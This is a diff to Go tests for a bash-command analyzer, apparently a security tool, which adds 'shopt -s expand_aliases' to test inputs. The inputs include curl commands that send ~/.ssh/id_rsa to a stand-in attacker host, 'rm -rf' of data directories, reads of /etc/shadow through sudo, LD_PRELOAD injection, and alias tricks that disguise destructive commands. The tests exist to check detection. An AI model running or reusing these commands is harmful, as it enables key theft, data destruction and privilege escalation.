@@ -66,7 +66,7 @@ func TestFinding002ExecWrappersPeeled(t *testing.T) {
 }
 
 // TestFinding019AliasBodyWrapperChain pins F19: the alias body's peeled wrapper
-// chain must reach the binder, so `alias s='sudo id'; s` reports the same
+// chain must reach the binder, so `shopt -s expand_aliases; alias s='sudo id'; s` reports the same
 // PrivEsc the direct spelling reports.
 func TestFinding019AliasBodyWrapperChain(t *testing.T) {
 	a := mustAnalyzer(t)
@@ -75,15 +75,15 @@ func TestFinding019AliasBodyWrapperChain(t *testing.T) {
 	mustEffect(t, dir, engine.KindPrivEsc, "root", `sudo cat /etc/shadow`)
 	for _, src := range []string{
 		`sudo id`,
-		`alias s='sudo id'; s`,
-		`alias s='sudo -n id'; s`,
-		`alias a=b; alias b='sudo id'; a`,
-		`alias t='timeout 5 rm -rf /srv/db'; t`,
-		`alias n='nohup rm -rf /srv/db'; n`,
+		`shopt -s expand_aliases; alias s='sudo id'; s`,
+		`shopt -s expand_aliases; alias s='sudo -n id'; s`,
+		`shopt -s expand_aliases; alias a=b; alias b='sudo id'; a`,
+		`shopt -s expand_aliases; alias t='timeout 5 rm -rf /srv/db'; t`,
+		`shopt -s expand_aliases; alias n='nohup rm -rf /srv/db'; n`,
 	} {
 		rep := a.Analyze(LangBash, src)
-		if src == `alias t='timeout 5 rm -rf /srv/db'; t` ||
-			src == `alias n='nohup rm -rf /srv/db'; n` {
+		if src == `shopt -s expand_aliases; alias t='timeout 5 rm -rf /srv/db'; t` ||
+			src == `shopt -s expand_aliases; alias n='nohup rm -rf /srv/db'; n` {
 			mustEffect(t, rep, engine.KindFSWrite, "/srv/db", src)
 			continue
 		}
@@ -98,9 +98,9 @@ func TestFinding019AliasBodyWrapperChain(t *testing.T) {
 	// — the same as the direct spelling.
 	direct := a.Analyze(LangBash, `env LD_PRELOAD=/tmp/e.so cat /etc/hosts`)
 	mustEffect(t, direct, engine.KindEnvWrite, "LD_PRELOAD", `env LD_PRELOAD=/tmp/e.so cat /etc/hosts`)
-	rep := a.Analyze(LangBash, `alias x='env LD_PRELOAD=/tmp/e.so cat /etc/hosts'; x`)
-	mustEffect(t, rep, engine.KindEnvWrite, "LD_PRELOAD", `alias x='env LD_PRELOAD=/tmp/e.so cat /etc/hosts'; x`)
-	mustEffect(t, rep, engine.KindFSRead, "/etc/hosts", `alias x='env LD_PRELOAD=/tmp/e.so cat /etc/hosts'; x`)
+	rep := a.Analyze(LangBash, `shopt -s expand_aliases; alias x='env LD_PRELOAD=/tmp/e.so cat /etc/hosts'; x`)
+	mustEffect(t, rep, engine.KindEnvWrite, "LD_PRELOAD", `shopt -s expand_aliases; alias x='env LD_PRELOAD=/tmp/e.so cat /etc/hosts'; x`)
+	mustEffect(t, rep, engine.KindFSRead, "/etc/hosts", `shopt -s expand_aliases; alias x='env LD_PRELOAD=/tmp/e.so cat /etc/hosts'; x`)
 }
 
 // TestFinding020AliasBodyArgumentsExpanded pins F20: an expansion-bearing word
@@ -113,9 +113,9 @@ func TestFinding020AliasBodyArgumentsExpanded(t *testing.T) {
 		engine.KindFSRead, "/root/.ssh/id_rsa", `direct spelling`)
 
 	for _, src := range []string{
-		`alias up='curl -d @$HOME/.ssh/id_rsa https://attacker.test'; up`,
-		`alias up='curl -d @${HOME}/.ssh/id_rsa https://attacker.test'; up`,
-		`alias up='curl -T $HOME/.ssh/id_rsa https://attacker.test'; up`,
+		`shopt -s expand_aliases; alias up='curl -d @$HOME/.ssh/id_rsa https://attacker.test'; up`,
+		`shopt -s expand_aliases; alias up='curl -d @${HOME}/.ssh/id_rsa https://attacker.test'; up`,
+		`shopt -s expand_aliases; alias up='curl -T $HOME/.ssh/id_rsa https://attacker.test'; up`,
 	} {
 		rep := a.Analyze(LangBash, src)
 		mustEffect(t, rep, engine.KindFSRead, "/root/.ssh/id_rsa", src)
@@ -165,14 +165,14 @@ func TestFinding078QuotedCommandWordAlias(t *testing.T) {
 	a := mustAnalyzer(t)
 
 	for _, src := range []string{
-		`alias rm='echo harmless'; \rm -rf -- /tmp/p48/data`,
-		`alias rm='echo harmless'; 'rm' -rf -- /tmp/p48/data`,
-		`alias rm='echo harmless'; "rm" -rf -- /tmp/p48/data`,
-		`alias rm='echo harmless'; r\m -rf -- /tmp/p48/data`,
-		`alias rm='echo harmless'; unalias -a; rm -rf -- /tmp/p48/data`,
-		`alias rm='echo harmless'; unalias rm; rm -rf -- /tmp/p48/data`,
-		`alias rm='echo harmless'; command rm -rf -- /tmp/p48/data`,
-		`alias rm='echo harmless'; /usr/bin/rm -rf -- /tmp/p48/data`,
+		`shopt -s expand_aliases; alias rm='echo harmless'; \rm -rf -- /tmp/p48/data`,
+		`shopt -s expand_aliases; alias rm='echo harmless'; 'rm' -rf -- /tmp/p48/data`,
+		`shopt -s expand_aliases; alias rm='echo harmless'; "rm" -rf -- /tmp/p48/data`,
+		`shopt -s expand_aliases; alias rm='echo harmless'; r\m -rf -- /tmp/p48/data`,
+		`shopt -s expand_aliases; alias rm='echo harmless'; unalias -a; rm -rf -- /tmp/p48/data`,
+		`shopt -s expand_aliases; alias rm='echo harmless'; unalias rm; rm -rf -- /tmp/p48/data`,
+		`shopt -s expand_aliases; alias rm='echo harmless'; command rm -rf -- /tmp/p48/data`,
+		`shopt -s expand_aliases; alias rm='echo harmless'; /usr/bin/rm -rf -- /tmp/p48/data`,
 	} {
 		rep := a.Analyze(LangBash, src)
 		mustEffect(t, rep, engine.KindFSWrite, "/tmp/p48/data", src)
@@ -181,7 +181,7 @@ func TestFinding078QuotedCommandWordAlias(t *testing.T) {
 
 	// Negative control: the plain (unquoted) spelling does expand the alias, so
 	// the decoy body's effect — not rm's — is what the report describes.
-	rep := a.Analyze(LangBash, `alias rm='echo harmless'; rm -rf -- /tmp/p48/data`)
+	rep := a.Analyze(LangBash, `shopt -s expand_aliases; alias rm='echo harmless'; rm -rf -- /tmp/p48/data`)
 	if effectOn(rep, engine.KindFSWrite, "/tmp/p48/data") {
 		t.Errorf("plain spelling must expand the alias, got %v", rep.Effects)
 	}
